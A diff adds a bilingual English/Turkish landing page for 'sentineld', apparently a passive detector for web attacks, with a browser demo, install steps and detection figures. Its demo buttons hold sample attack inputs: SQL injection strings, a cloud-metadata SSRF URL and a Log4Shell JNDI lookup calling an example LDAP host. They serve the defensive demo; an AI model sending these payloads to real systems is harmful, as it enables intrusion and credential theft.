@@ -1,0 +1,117 @@
+<!doctype html>
+<!-- [[English||Türkçe]] is resolved by scripts/build-site.py, which writes one page per language. -->
+<html lang="[[en||tr]]">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>sentineld · [[spots web attacks, live demo||web saldırılarını fark eder, canlı demo]]</title>
+<meta name="description" content="[[A passive detector for web attacks in requests, logs and code. Try the real engine in your browser; nothing is uploaded.||İsteklerde, loglarda ve kodda web saldırılarını fark eden pasif bir araç. Gerçek motoru tarayıcında dene, hiçbir şey yüklenmez.]]">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'wasm-unsafe-eval'; worker-src 'self'; connect-src 'self'; img-src 'self'; style-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+<meta property="og:title" content="sentineld">
+<meta property="og:image" content="https://shizukaprotect.github.io/sentineld/[[hero||hero-tr]].jpg">
+<link rel="alternate" hreflang="en" href="https://shizukaprotect.github.io/sentineld/">
+<link rel="alternate" hreflang="tr" href="https://shizukaprotect.github.io/sentineld/tr/">
+<link rel="icon" href="[[||../]]icon.png">
+<link rel="stylesheet" href="[[||../]]style.css">
+</head>
+<body data-root="[[||../]]">
+<a class="skip" href="#demo">[[Skip to the demo||Demoya geç]]</a>
+<header><div class="wrap">
+  <a class="brand" href="#top">SENTIN<span>ELD</span></a>
+  <a class="opt" href="#demo">Demo</a><a class="opt" href="#install">[[Install||Kurulum]]</a><a class="opt" href="#measured">[[Measured||Ölçümler]]</a>
+  <a href="https://github.com/shizukaprotect/sentineld">GitHub</a><a href="[[tr/||../]]" lang="[[tr||en]]" hreflang="[[tr||en]]">[[Türkçe||English]]</a>
+</div></header>
+
+<div class="hero" id="top">
+  <img src="[[||../]]shizu.jpg" width="1254" height="1254" alt="[[Shizu the seal, leaning back in sunglasses and headphones under a neon sign||Fok Shizu, neon tabelanın altında güneş gözlüğü ve kulaklığıyla arkasına yaslanmış]]">
+  <div class="wrap">
+    <h1>SENTIN<span>ELD</span></h1>
+    <p class="lead">[[Spots web attacks in requests, logs and code. Watches quietly, never strikes back.||İsteklerde, loglarda ve kodda web saldırılarını fark eder. Sessizce izler, saldırmaz.]]</p>
+    <ul class="pills"><li>[[PASSIVE||PASİF]]</li><li>[[15 AGENTS||15 AJAN]]</li><li>[[NO DEPENDENCIES||BAĞIMLILIK YOK]]</li></ul>
+    <a class="btn main" href="#demo">[[Try it now||Hemen dene]]</a><a class="btn" href="#install">[[Install||Kur]]</a>
+  </div>
+</div>
+
+<main class="wrap">
+<h2 id="demo"><i>01</i>[[Live demo||Canlı demo]]<small>[[REAL ENGINE · YOUR DEVICE||GERÇEK MOTOR · SENİN CİHAZIN]]</small></h2>
+<div class="demo">
+  <div class="bar">
+    <div role="tablist" aria-label="Demo">
+      <button role="tab" id="tab-live" aria-controls="panel-live" aria-selected="true">[[Live log||Canlı log]]</button><button role="tab" id="tab-request" aria-controls="panel-request" aria-selected="false" tabindex="-1">[[Request||İstek]]</button><button role="tab" id="tab-code" aria-controls="panel-code" aria-selected="false" tabindex="-1">[[Code||Kod]]</button>
+    </div>
+    <span class="status wait" id="status" role="status"><span id="status-text">[[Loading the engine…||Motor yükleniyor…]]</span></span>
+  </div>
+
+  <div class="panel" id="panel-live" role="tabpanel" aria-labelledby="tab-live">
+    <div class="wide">
+      <div class="stats"><span><b id="n-lines">0</b>[[lines||satır]]</span><span><b id="n-alerts">0</b>[[alerts||uyarı]]</span><span><b id="live-ms">–</b>[[for the last line||son satır için]]</span></div>
+      <div class="chips" id="attacks">
+        <button class="danger" data-attack="sqli">[[Send SQL injection||SQL enjeksiyonu gönder]]</button><button class="danger" data-attack="xss">[[Send XSS||XSS gönder]]</button><button class="danger" data-attack="traversal">[[Send path traversal||Dizin gezme gönder]]</button><button class="danger" data-attack="log4shell">[[Send Log4Shell||Log4Shell gönder]]</button>
+        <button id="pause">[[Pause||Duraklat]]</button><label>[[Open your own log||Kendi logunu aç]]<input type="file" id="own-log" accept=".log,.txt,text/plain"></label>
+      </div>
+      <p class="note" id="file-note" role="status"></p>
+    </div>
+    <div><label>[[TRAFFIC (made up)||TRAFİK (kurgusal)]]</label><ul class="out scroll" id="traffic" tabindex="0" aria-label="[[Traffic||Trafik]]"></ul></div>
+    <div><label>[[ALERTS||UYARILAR]]</label><ul class="out scroll" id="alerts" tabindex="0" aria-label="[[Alerts||Uyarılar]]"></ul></div>
+  </div>
+
+  <div class="panel" id="panel-request" role="tabpanel" aria-labelledby="tab-request" hidden>
+    <div>
+      <label for="target">[[ADDRESS||ADRES]]</label><input type="text" id="target" value="/?note=it%27s&amp;user=admin%27--&amp;page=1" autocapitalize="off" autocomplete="off" spellcheck="false">
+      <label for="body">[[BODY (form or JSON)||GÖVDE (form veya JSON)]]</label><textarea id="body" spellcheck="false" autocapitalize="off"></textarea>
+      <label for="agent">USER-AGENT</label><input type="text" id="agent" value="Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/143.0 Safari/537.36" autocapitalize="off" autocomplete="off" spellcheck="false">
+      <div class="chips" id="request-examples">
+        <button data-target="/search?q=red+shoes&amp;page=2">[[Ordinary search||Sıradan arama]]</button><button data-target="/item?id=1%2527%2520OR%25201%253D1">[[Double encoding||Çift kodlama]]</button><button data-target="/item?id=1/*!50000UNION*//*!50000SELECT*/1,2">[[Hidden in comments||Yoruma gizlenmiş]]</button><button data-target="/api/login" data-body='{"user": "admin&apos;--", "password": "x"}'>[[Inside JSON||JSON içinde]]</button><button data-target="/fetch?url=http://169.254.169.254/latest/meta-data/">[[Cloud metadata||Bulut bilgisi]]</button><button data-target="/" data-agent="${jndi:ldap://203.0.113.66/a}">Log4Shell</button>
+      </div>
+    </div>
+    <div><div class="head"><label>[[RESULT, AS YOU TYPE||SONUÇ, SEN YAZARKEN]]</label><b id="request-ms"></b></div><ul class="out" id="request-out" aria-live="polite"></ul></div>
+  </div>
+
+  <div class="panel" id="panel-code" role="tabpanel" aria-labelledby="tab-code" hidden>
+    <div>
+      <label for="file">[[FILE||DOSYA]]</label><select id="file"><option>app.py</option><option>server.js</option><option>page.php</option><option>Dockerfile</option></select>
+      <label for="code">[[CODE (edit it)||KOD (değiştirebilirsin)]]</label><textarea id="code" spellcheck="false" autocapitalize="off"></textarea>
+    </div>
+    <div><div class="head"><label>[[RESULT, AS YOU TYPE||SONUÇ, SEN YAZARKEN]]</label><b id="code-ms"></b></div><ul class="out" id="code-out" aria-live="polite"></ul></div>
+    <div class="wide" id="fixed" hidden><label>[[SUGGESTED FIX||ÖNERİLEN DÜZELTME]]</label><pre id="fixed-code" tabindex="0"></pre><p class="note" id="fixed-why"></p></div>
+  </div>
+</div>
+<p class="note">[[This is the real Python engine, running in your browser through WebAssembly (about 13 MB on the first visit, less when compressed). What you type or open stays on your device. The traffic is made up and uses example addresses. Messages are in English.||Bu, tarayıcında WebAssembly ile çalışan gerçek Python motorudur (ilk açılışta yaklaşık 13 MB, sıkıştırılınca daha az). Yazdıkların ve açtığın dosyalar cihazında kalır. Trafik kurgusaldır, örnek adresler kullanır. Uyarı metinleri İngilizcedir.]]</p>
+<noscript><p>[[The demo needs JavaScript.||Demo için JavaScript gerekir.]]</p></noscript>
+
+<h2 id="highlights"><i>02</i>[[Highlights||Öne çıkanlar]]<small>[[DETECT · WATCH · FIX||TESPİT · İZLEME · DÜZELTME]]</small></h2>
+<div class="cards">
+  <div class="card"><em>[[DETECT||TESPİT]]</em><h3>[[Field by field||Alan alan]]</h3><p>[[SQL and command injection, XSS, path traversal, Log4Shell, SSRF and more, seen through encoding tricks.||SQL ve komut enjeksiyonu, XSS, dizin gezme, Log4Shell, SSRF ve dahası, kodlama hilelerinin ardında bile.]]</p></div>
+  <div class="card"><em>[[FOLLOW||İZLEME]]</em><h3>[[As it happens||Olduğu anda]]</h3><p>[[Follows a live log through rotation and writes one alert per line, with bounded memory.||Canlı logu döndürülse de izler, her uyarıyı tek satır yazar, belleği sınırlı kalır.]]</p></div>
+  <div class="card"><em>[[AGENTS||AJANLAR]]</em><h3>[[15 on the team||15 ajanlık ekip]]</h3><p>[[They scan your project together and link attacks in the log to weak spots in the code.||Projeni birlikte tarar, logdaki saldırıyı koddaki zayıf noktayla eşleştirir.]]</p></div>
+  <div class="card"><em>[[DEV||GELİŞTİRME]]</em><h3>[[Writes, then proves||Yazar, sonra kanıtlar]]</h3><p>[[A model can write the patch; ordinary code and your tests have the last word.||Yamayı model yazabilir, son sözü sıradan kod ve testlerin söyler.]]</p></div>
+</div>
+
+<h2 id="install"><i>03</i>[[Install||Kurulum]]<small>PYTHON 3.9+</small></h2>
+<pre tabindex="0">git clone https://github.com/shizukaprotect/sentineld
+cd sentineld
+pip install .
+
+sentineld logs access.log --min-severity MEDIUM   # [[analyse a log||bir logu incele]]
+sentineld logs access.log --follow                # [[watch it live||canlı izle]]
+sentineld agents run .                            # [[scan a project||projeyi tara]]</pre>
+<p><a class="btn" href="https://github.com/shizukaprotect/sentineld/blob/main/[[README.md||README.tr.md]]">[[Read the guide||Kılavuzu oku]]</a></p>
+
+<h2 id="measured"><i>04</i>[[Measured||Ölçümler]]<small>[[PUBLIC DATA||AÇIK VERİ]]</small></h2>
+<table><thead><tr><th>[[HttpParams data set||HttpParams veri seti]]</th><th>[[Values||Değer]]</th><th>[[Found||Yakalanan]]</th></tr></thead><tbody>
+<tr><td>[[SQL injection||SQL enjeksiyonu]]</td><td>[[10,852||10.852]]</td><td>[[93.6%||%93,6]]</td></tr><tr><td>XSS</td><td>532</td><td>[[70.9%||%70,9]]</td></tr>
+<tr><td>[[Command injection||Komut enjeksiyonu]]</td><td>89</td><td>[[64.0%||%64,0]]</td></tr><tr><td>[[Path traversal||Dizin gezme]]</td><td>290</td><td>[[50.7%||%50,7]]</td></tr>
+<tr><td>[[Ordinary values||Sıradan değerler]]</td><td>[[19,304||19.304]]</td><td>[[0 false alarms||0 yanlış alarm]]</td></tr></tbody></table>
+<p class="note">[[Data not looked at while tuning, at MEDIUM and above. There is no production traffic in it.||Ayar yapılırken bakılmayan veri, MEDIUM ve üstü. Gerçek sunucu trafiği içermez.]] <a href="https://github.com/shizukaprotect/sentineld/blob/main/benchmarks/README.md">[[Method||Yöntem]]</a></p>
+
+<h2 id="limits"><i>05</i>[[Limits||Sınırlar]]<small>[[READ BEFORE BLOCKING||ENGELLEMEDEN ÖNCE OKU]]</small></h2>
+<ul class="limits">
+  <li><b>[[It misses things and raises false alarms.||Kaçırır ve yanlış alarm verir.]]</b> [[A clean result is not proof of safety. Alert first, block later.||Temiz sonuç güvenlik kanıtı değildir. Önce uyar, sonra engelle.]]</li>
+  <li><b>[[Logs in Common and Combined format only.||Yalnızca Common ve Combined log biçimleri.]]</b> [[Slow or distributed password guessing is not detected.||Yavaş veya dağıtık parola denemeleri yakalanmaz.]]</li>
+  <li><b>[[Code is followed within one file.||Kod tek dosya içinde izlenir.]]</b> [[It does not replace a review.||İncelemenin yerini tutmaz.]]</li>
+</ul>
+</main>
+<footer><div class="wrap">[[Code: MIT. The Shizu character and artwork are © 2026 shizukaprotect, all rights reserved.||Kod: MIT. Shizu karakteri ve görselleri © 2026 shizukaprotect, tüm hakları saklıdır.]] [[Demo runtime:||Demo altyapısı:]] <a href="https://pyodide.org">Pyodide</a> (MPL-2.0). [[Font:||Yazı tipi:]] <a href="[[||../]]OFL-DMSans.txt">DM Sans</a> (OFL).<br>[[From the same family:||Aynı aileden:]] <a href="https://shizukaprotect.github.io/hushhound/">hushhound</a> · <a href="https://shizukaprotect.github.io/frostkey/">FrostKey</a> · <a href="https://github.com/shizukaprotect/shizukalab">ShizukaProtect</a> · <a href="https://github.com/shizukaprotect/mediashizu">MediaShizu</a></div></footer>
+<script src="[[||../]]app.js" defer></script>
+</body>
+</html>
